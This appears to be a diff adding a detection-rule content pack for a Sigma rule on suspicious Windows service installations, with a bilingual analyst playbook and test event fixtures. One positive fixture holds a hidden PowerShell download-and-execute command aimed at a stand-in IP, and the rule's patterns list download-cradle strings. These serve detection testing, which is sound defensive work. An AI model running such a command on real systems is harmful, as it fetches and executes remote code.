@@ -1,0 +1,137 @@
+{
+  "rule": {
+    "id": "1d61f71d-59d2-479e-9562-4ff5f4ead16b",
+    "title": "Suspicious Service Installation",
+    "level": "high",
+    "status": "test",
+    "author": "pH-T (Nextron Systems), Florian Roth (Nextron Systems)",
+    "path": "windows/builtin/system/service_control_manager/win_system_service_install_susp.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/builtin/system/service_control_manager/win_system_service_install_susp.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1543.003"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se instaló un nuevo servicio de Windows (log System, Event ID 7045) cuyo ImagePath contiene un patrón típico de servicios maliciosos, como flags ocultos de PowerShell, descargas, rutas ADMIN$ o binarios en Temp/Perflogs.",
+      "what_it_detects": "Evento 7045 del Service Control Manager donde ImagePath contiene ' -nop ', ' -sta ', ' -w hidden ', ':\\Temp\\', '.downloadfile(', '.downloadstring(', '\\ADMIN$\\', '\\Perflogs\\' o '&&'.",
+      "why_it_matters": "Los atacantes crean o modifican servicios de Windows (T1543.003) para persistir y ejecutar código como SYSTEM. Herramientas de ejecución remota tipo PsExec y frameworks de post-explotación suelen dejar binarios en ADMIN$ o lanzar PowerShell oculto así.",
+      "triage_steps": [
+        "Revise el ImagePath completo, ServiceName, ServiceType, StartType y AccountName; decodifique cualquier base64 o URL de descarga.",
+        "Identifique el patrón coincidente: descarga o PowerShell oculto es casi seguro malicioso; Temp, Perflogs o ADMIN$ requieren contexto.",
+        "Busque el origen: eventos 4624 tipo 3 y 5145 sobre ADMIN$ en el host +/- 15 minutos para identificar usuario remoto e IP de origen.",
+        "Ubique el binario en disco, obtenga hash, firmante y reputación; verifique si el servicio sigue existiendo (sc qc).",
+        "Revise la creación de procesos (hijos de services.exe) y conexiones salientes del host alrededor del evento.",
+        "Pivotee por la misma IP de origen, usuario y nombre de servicio en otros hosts y revise alertas previas de esas entidades."
+      ],
+      "false_positives": [
+        "Herramientas legítimas de administración o despliegue (por ejemplo PsExec usado por TI, instaladores) que copian binarios por ADMIN$ o Temp.",
+        "Instaladores o scripts de proveedores que usan cadenas '&&' en el comando del servicio; confirme con registros de cambios."
+      ],
+      "response_steps": [
+        "Confirme con el responsable del sistema o el ticket de cambio si la instalación fue autorizada.",
+        "Si es malicioso, aísle el host y deshabilite la cuenta usada en el inicio de sesión remoto.",
+        "Detenga y elimine el servicio y ponga en cuarentena el binario tras recolectar evidencia (hash, archivo, logs).",
+        "Busque el mismo ImagePath, hash o IP de origen en todo el entorno y restablezca credenciales expuestas.",
+        "Restaure el host desde un estado confiable si se confirma compromiso a nivel SYSTEM."
+      ],
+      "severity_rationale": "Nivel alto porque estos patrones de ImagePath rara vez aparecen en servicios legítimos e indican ejecución como SYSTEM o movimiento lateral."
+    },
+    "en": {
+      "summary": "A new Windows service was installed (System log, Event ID 7045) whose ImagePath contains a pattern typical of malicious services, such as hidden PowerShell flags, download cradles, ADMIN$ paths or Temp/Perflogs binaries.",
+      "what_it_detects": "Service Control Manager event 7045 where ImagePath contains ' -nop ', ' -sta ', ' -w hidden ', ':\\Temp\\', '.downloadfile(', '.downloadstring(', '\\ADMIN$\\', '\\Perflogs\\' or '&&'.",
+      "why_it_matters": "Attackers create or modify Windows services (T1543.003) to persist and run code as SYSTEM. Remote execution tools such as PsExec-style utilities and post-exploitation frameworks often drop binaries in ADMIN$ or launch hidden PowerShell this way.",
+      "triage_steps": [
+        "Read the full ImagePath, ServiceName, ServiceType, StartType and AccountName; decode any base64 or download URL in the command.",
+        "Check which pattern matched: download cradle or hidden PowerShell is near-certain malicious; Temp, Perflogs or ADMIN$ needs context.",
+        "Find the source: check 4624 type 3 logons and 5145 ADMIN$ share access on the host within +/- 15 minutes to identify the remote user and source IP.",
+        "Look for the binary on disk, get its hash, signer and reputation; check if the service still exists (sc qc).",
+        "Review process creation on the host (services.exe children) and outbound network connections around the event.",
+        "Pivot on the same source IP, user and service name across other hosts for lateral movement, and check earlier alerts for these entities."
+      ],
+      "false_positives": [
+        "Legitimate admin or deployment tools (e.g. PsExec used by IT, software installers) that copy service binaries via ADMIN$ or Temp.",
+        "Vendor installers or scripts using '&&' chains in service command lines; confirm with change records."
+      ],
+      "response_steps": [
+        "Confirm with the system owner or change ticket whether the installation was authorized.",
+        "If malicious, isolate the host and disable the account used for the remote logon.",
+        "Stop and delete the service and quarantine its binary after collecting evidence (hash, file, event logs).",
+        "Hunt for the same ImagePath, hash or source IP across the environment and reset exposed credentials.",
+        "Restore the host from a known-good state if SYSTEM-level compromise is confirmed."
+      ],
+      "severity_rationale": "High fits because these ImagePath patterns rarely appear in legitimate services and indicate SYSTEM-level code execution or lateral movement."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Service launching hidden PowerShell download cradle",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "WinUpdSvc",
+          "ImagePath": "%COMSPEC% /c powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).downloadstring('http://203.0.113.10/a')\"",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "Service binary executed from ADMIN$ share",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-FILE01.andes.example.com",
+          "ServiceName": "xRtSvc",
+          "ImagePath": "\\\\SRV-FILE01\\ADMIN$\\xrt.exe",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate service installed from Program Files",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "WS-0142.andes.example.com",
+          "ServiceName": "ExampleAgent",
+          "ImagePath": "\"C:\\Program Files\\Example\\agent.exe\" --service",
+          "ServiceType": "user mode service",
+          "StartType": "auto start",
+          "AccountName": "LocalSystem"
+        }
+      },
+      {
+        "description": "PowerShell with -NoProfile spelled out (no ' -nop ' substring) from System32",
+        "event": {
+          "Provider_Name": "Service Control Manager",
+          "EventID": 7045,
+          "Channel": "System",
+          "Computer": "SRV-APP02.andes.example.com",
+          "ServiceName": "MaintTask",
+          "ImagePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -File C:\\Scripts\\maint.ps1",
+          "ServiceType": "user mode service",
+          "StartType": "demand start",
+          "AccountName": "LocalSystem"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
